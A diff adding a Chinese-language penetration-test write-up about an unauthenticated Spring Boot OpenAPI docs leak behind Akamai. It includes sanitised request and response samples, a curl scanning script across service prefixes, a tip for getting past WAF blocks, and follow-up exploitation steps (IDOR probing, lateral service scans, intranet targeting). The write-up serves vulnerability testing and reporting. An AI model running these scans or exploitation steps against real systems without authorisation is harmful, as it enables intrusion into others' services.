@@ -1,0 +1,152 @@
+# BFF /v3/api-docs 未授权 OpenAPI 泄露（springdoc，Akamai 前置）
+
+## 一、本质
+Spring Boot BFF 使用 springdoc-openapi 生成 /v3/api-docs，且该路径未纳入鉴权白名单 →
+匿名 GET 直接拿到完整 OpenAPI 3.0 规范：
+- info.title（暴露应用/模块业务定位）
+- servers[].url = 内部后端主机名（*.<env>.<corp-domain>，公网 DNS NXDOMAIN）
+- paths（完整业务端点地图，含路径参数名）
+- components.schemas（数据模型/枚举字段）
+- security（常为 [{"bearer-key":[]}]，说明「文档声明了鉴权但文档本身未鉴权」）
+
+业务端点仍受 Spring Security 保护（401 空体 + WWW-Authenticate: Bearer），
+因此这是**文档面/数据面鉴权不一致**，属信息泄露，不等同接口未授权。
+
+同一组织通常不是单点：/<app>/bff、/<app>/backend、/<app>/<svc>、/services/<svc> 等前缀
+并存时，逐个打 v3/v2 常常连续命中（本门户实测 3 处）。
+
+## 二、实测请求/响应（形态样例，已脱敏）
+
+### 1) 主证据：匿名读文档
+```
+GET /<app>/bff/v3/api-docs HTTP/1.1
+Host: <portal>.<corp-domain>
+Accept: application/json
+```
+```
+HTTP/1.1 200 OK
+Content-Type: application/json
+Content-Length: 67376
+
+{"openapi":"3.0.1",
+ "info":{"title":"Entradas Externas BFF"},
+ "servers":[{"url":"https://<bff-svc>.<env>.<corp-domain>","description":"Generated server url"}],
+ "paths":{ /* 29 项 */ },
+ "components":{"schemas":{ /* 61 项 */ }},
+ "security":[{"bearer-key":[]}]}
+```
+
+解析结果（示例量级）：
+```
+openapi = 3.0.1
+title   = Entradas Externas BFF
+servers = ["https://<bff-svc>.prd.<corp-domain>"]   # 内部专用名，DNS NXDOMAIN，不可直连
+paths = 29, schemas = 61, security = [{"bearer-key": []}]
+```
+文档中暴露的业务面（脱敏后举例）：
+```
+POST/GET /v1/propostas-investimento
+POST/GET /v1/propostas-custeio
+GET      /v1/projetos-tecnicos
+GET      /v1/operacoes/{idOperacaoBanco}      <- 路径参数即越权候选
+GET      /v1/dados-produto
+POST     /v1/simulacao/pdf                    <- 文档生成/PDF 渲染面
+GET      /v1/precificacoes
+GET      /v1/regra-negocio
+```
+
+### 2) 对照：业务端点匿名 401
+```
+GET /<app>/bff/v1/produtos-disponiveis HTTP/1.1
+Host: <portal>.<corp-domain>
+```
+```
+HTTP/1.1 401 Unauthorized
+Content-Length: 0
+```
+
+### 3) 对照：唯一设计公开端点 200（排除全局拦截误报）
+```
+GET /<app>/bff/v1/mobile-version HTTP/1.1
+Host: <portal>.<corp-domain>
+```
+```
+HTTP/1.1 200 OK
+{"versaoMinima":"2.13.0"}
+```
+
+### 4) 阴性/边界
+```
+GET /<app>/bff/v2/api-docs      -> 404   （该 BFF 只有 v3，不走 springfox）
+GET /<app>/bff/swagger-ui.html  -> 403   （Akamai 拦截页，注意与「不存在」区分）
+GET /<app>/bff/actuator/*       -> 403   （Akamai 拦截页）
+```
+两次独立请求均 200 / 67376B、内容一致 ⇒ 稳定可复现，非缓存偶然。
+
+### 5) 同一门户多点暴露（同族第二、三处，证据形态）
+```
+GET /<app>/<svc2>/bff/v3/api-docs HTTP/1.1
+Host: <portal>.<corp-domain>
+```
+```
+HTTP/1.1 200 OK
+Content-Type: application/json
+Content-Length: 66411
+
+{"openapi":"3.0.1",
+ "info":{"title":"API - <业务域>-operacao-bff"},
+ "servers":[{"url":"https://<svc2>-<域>-bff.prd.<corp-domain>"}],
+ "paths":{ /* 21 项 */ },
+ "components":{"schemas":{ /* 60 项 */ }}}
+```
+```
+GET /<app>/<svc3>/api/v3/api-docs HTTP/1.1   # 注意此处是 /<svc3>/api 而非 /bff
+Host: <portal>.<corp-domain>
+```
+```
+HTTP/1.1 200 OK
+Content-Type: application/json
+Content-Length: 5203
+
+{"openapi":"3.0.1",
+ "info":{"title":"<域>-chat-api"},
+ "servers":[{"url":"https://<svc3>-chat-api.prd.<corp-domain>"}],
+ "paths":{ /* 6 项 */ }}
+```
+对照（同批业务端点，全部 401/0B）：/<app>/<svc2>/bff/v1/produtos/1、/<app>/<svc3>/api/v1/notificacao、/<app>/<svc3>/api/v1/chat/1/1。
+判读：标题/路径命名说明这是操作（编译下载/导出）与聊天通知两个独立服务，属同一配置失误的重复犯，等于额外暴露两个内部主机名与完整接口地图。
+
+## 三、判定清单
+| 观察 | 结论 |
+|---|---|
+| 200 + application/json + json.load 成功 + 含 openapi/paths | 文档未授权可读，成立 |
+| servers[].url 为内网专用名且 DNS NXDOMAIN | 内部主机名泄露（情报价值，非直连入口） |
+| 同批业务端点 401 空体，公开端点 200 | 鉴权不一致确证，严重度按 medium（信息泄露） |
+| 200 但 content-type text/html | SPA 回落/代理页，假阳性 |
+| 403 HTML 固定长度 | Akamai 规则拦截，换 UA/补 Origin-Referer 再试 |
+
+## 四、复现脚本
+```bash
+HOST='<portal>.<corp-domain>'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0 Safari/537.36'
+for P in /<app>/bff /<app>/<svc2>/bff /<app>/<svc3>/api /services/<svc>; do
+  curl -sk --noproxy '*' -A "$UA" -o "doc$(echo "$P"|tr / _).json" \
+       -w "$P -> %{http_code} %{content_type} %{size_download}\n" \
+       "https://$HOST$P/v3/api-docs"
+  sleep 3
+done
+python3 - <<'PY'
+import json,glob
+for f in glob.glob('doc_*.json'):
+    try: d=json.load(open(f))
+    except Exception: print(f,'not-json'); continue
+    print(f, d['info']['title'], [s.get('url') for s in d.get('servers',[])],
+          'paths', len(d.get('paths',{})), 'schemas', len(d.get('components',{}).get('schemas',{})))
+PY
+```
+
+## 五、后续利用方向
+1. 用 paths 里的 {id}/{idOperacao*}/{cpfCnpj} 类参数做 IDOR/越权定向测试（先拿合法测试账号，否则只能验证 401）。
+2. schemas 里的必填字段与枚举值 → 构造合法请求体，减少盲猜。
+3. 不同前缀（/<app>/bff、/<app>/backend、/<app>/<svc>、/services/<svc>）逐个试 v3/v2——同一组织常见多点暴露，一条命中后必须横向扫同门户其它服务名。
+4. 内部主机名可用于内网阶段的目标命名，公网不可直连，别在上面浪费时间。
